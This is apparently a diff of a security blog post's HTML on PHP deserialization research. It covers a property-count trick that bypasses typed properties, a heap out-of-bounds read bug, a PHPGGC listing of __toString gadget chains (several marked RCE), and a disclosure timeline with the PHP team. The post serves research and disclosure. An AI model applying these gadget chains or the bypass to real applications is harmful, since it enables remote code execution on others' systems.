-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>PHP Warning:  unserialize<span style="color:#f92672">()</span>: Unexpected end of serialized data in /tmp/type-confusion-php-typed-properties.php on line <span style="color:#ae81ff">16</span>
-</span></span><span style="display:flex;"><span>PHP Warning:  unserialize<span style="color:#f92672">()</span>: Error at offset <span style="color:#ae81ff">55</span> of <span style="color:#ae81ff">57</span> bytes in /tmp/type-confusion-php-typed-properties.php on line <span style="color:#ae81ff">16</span>
-</span></span><span style="display:flex;"><span>object<span style="color:#f92672">(</span>Foo<span style="color:#f92672">)</span><span style="color:#75715e">#2 (1) {</span>
-</span></span><span style="display:flex;"><span>  <span style="color:#f92672">[</span><span style="color:#e6db74">&#34;prop&#34;</span><span style="color:#f92672">]=</span>&gt;
-</span></span><span style="display:flex;"><span>  string<span style="color:#f92672">(</span>3<span style="color:#f92672">)</span> <span style="color:#e6db74">&#34;baz&#34;</span>
-</span></span><span style="display:flex;"><span><span style="color:#f92672">}</span>
-</span></span></code></pre></div><p>Bar::$a MUST be an integer but it is an object (Foo).</p>
-<div class="bd-callout bd-callout-warning rounded-3">
-<p><strong>Limitation:</strong></p>
-<p>The property count manipulation trick coverage to bypass typed properties:</p>
-<ul>
-<li><strong>PHP 7.4, PHP 8.0-8.5</strong>.</li>
-<li><span class="text-danger">Doesn&rsquo;t work</span> in PHP 8.6.</li>
-</ul>
-</div>
-<p>Bypassing typed properties is <strong>especially dangerous for PHP internal (built-in) classes</strong> and that issue can even lead to RCE if the right conditions are met. (AAR, AAW, OOBR, OOBW, vector-to-vector or even RCE)</p>
-<p>When I was checking PHP github, I found <a href="https://github.com/php/php-src/issues/22257">an interesting Heap OOB Read bug</a> that used both <code>SplMaxHeap</code> and property count tricks to trigger the <code>__toString()</code> method of the <code>Exception</code> class and bypass the typed property limitation.</p>
-<p><code>Exception::getTraceAsString</code> expects <code>$trace</code> to be an array; The wrong type results Heap OOBR. (Type confusion to OOBR)</p>
-<p>They <a href="https://github.com/php/php-src/pull/22263">fixed</a> the bug in PHP 8.6.0 (19 Nov 2026) but I think they forgot to fix the older PHP versions as well. (8.2, 8.3, 8.4 and 8.5)</p>
-<p>Also, no one has documented the <code>SplMaxHeap</code> class behavior or property count manipulation trick. Their test is based on <code>SplMaxHeap</code> and probably it misled them.</p>
-<p>I will contact the PHP team about this bug.</p>
+<p>While reviewing PHP&rsquo;s GitHub repository, I came across an interesting <a href="https://github.com/php/php-src/issues/22257">OOB Read bug</a>.
+The bug invoked the <code>Exception::__toString()</code> method, while a <a href="../../../posts/en/php-bypass-typed-properties-and-wakeup-trick/">property count manipulation trick</a> bypassed the type  constraint on the <code>$trace</code> property. Igor Sak-Sakovskiy (Positive Technologies) reported the issue on June 8, 2026.</p>
 </div>
 <h4 class="text-success mt-4" id="4-other-__tostring-gcs">4. Other __toString GCs</h4>
 <div class="ms-4">
-<p>In PHPGGC there are a few <code>__toString()</code> based GCs and you can use them.</p>
+<p>PHPGGC includes a few <code>__toString()</code> based gadget chains that you can use.</p>
 <div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>$./phpggc -l | grep <span style="color:#e6db74">&#39;__toString&#39;</span>
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span>CodeIgniter4/FR1               4.0.0 &lt;<span style="color:#f92672">=</span> 4.3.6                    File read               __toString      *    
@@ -500,14 +432,56 @@ We <span class="text-danger">DO NOT</span> take any responsibility for any misus
 </span></span><span style="display:flex;"><span>WordPress/RCE1                 &lt;<span style="color:#f92672">=</span> 6.3.1                          RCE: Function Call      __toString      *    
 </span></span><span style="display:flex;"><span>ZendFramework/RCE2             1.11.12 &lt;<span style="color:#f92672">=</span> 1.12.20                RCE: Function Call      __toString      *    
 </span></span></code></pre></div></div>
-<hr>
 <div class="bd-callout bd-callout-success rounded-3">
 <p>The GCs and wrappers will be available in <a href="https://github.com/ambionics/phpggc">PHPGGC</a> soon. To access them before that you can use <a href="https://github.com/mir-hossein/phpggc">this link</a>. (Check branches)</p>
 </div>
+<h3 class="mt-5" id="timeline">Timeline</h3>
+<hr>
+<table class="table table-striped table-dark table-responsive align-middle">
+  <thead>
+    <tr>
+      <th scope="col" class="nowrap col-3">Date</th>
+      <th scope="col">Description</th>
+    </tr>
+  </thead>
+  <tbody class="table-group-divider">
+    <tr>
+      <td scope="row">2025-Nov-20</td>
+      <td>PHP 8.5 was released.</td>
+    </tr>
+    <tr>
+      <td scope="row">2026-Jun-08</td>
+      <td>
+<p><a href="https://github.com/php/php-src/issues/22257">A Heap OOBR bug</a> was reported to the PHP team that silently used the <code>SplMaxHeap</code> class. By Igor Sak-Sakovskiy (Positive Technologies).</td>
+</tr>
+<tr>
+<td scope="row">2026-Nov-19</td>
+<td>PHP 8.6 was released.</td>
+</tr>
+<tr>
+<td scope="row">2026-Nov-29</td>
+<td>The blog post was published.</td>
+</tr>
+<tr>
+<td scope="row">2026-Nov-29</td>
+<td>
+I contacted the PHP team about the trick. <a href="https://github.com/php/php-src/issues/25884">The issue link #25884</a>.</td>
+</tr>
+<tr>
+<td scope="row">2026-Nov-29</td>
+<td>The PHP team responded that the behavior of these classes is expected.</td>
+</tr>
+<tr>
+<td scope="row">2026-Dec-09</td>
+<td>The blog post was updated and split.</td>
+</tr></p>
+  </tbody>
+</table>
 <h3 class="mt-5" id="conclusion">Conclusion</h3>
 <hr>
-<p><strong>Wrong assumptions</strong> and <strong>unexpected/undocumented behaviors of a programming language</strong> are dangerous; so I decided to document these issues.</p>
-<p>The PHP team does not consider <a href="https://github.com/php/php-src/security">unserialization-related issues as security issues</a>; however, I will contact them to make changes if they see fit.</p>
+<p>I decided to document a PHP behavior that had not been documented before. The PHP team does not consider <a href="https://github.com/php/php-src/security">unserialization-related issues as security issues</a>; however, I <a href="https://github.com/php/php-src/issues/25884">contacted</a> them and left it to them to decide whether any changes were needed. They emphasized that this behavior is expected, but I believe it is unexpected because unserialization for these classes is implemented incorrectly.</p>
+<p>These classes are complete binary trees. Saving and restoring a complete binary tree is straightforward: it can be represented as an array and reconstructed using indices. Therefore, unserialization <strong>DOES NOT REQUIRE</strong> comparisons.</p>
+<p>So, I&rsquo;ll contact them again.</p>
 <div class="bd-callout bd-callout-warning rounded-3">
 <p>This blog post is part of <a href="../../../research/#PHP-Deserialization">a larger research project</a>. More articles will be published gradually.</p>
 </div>
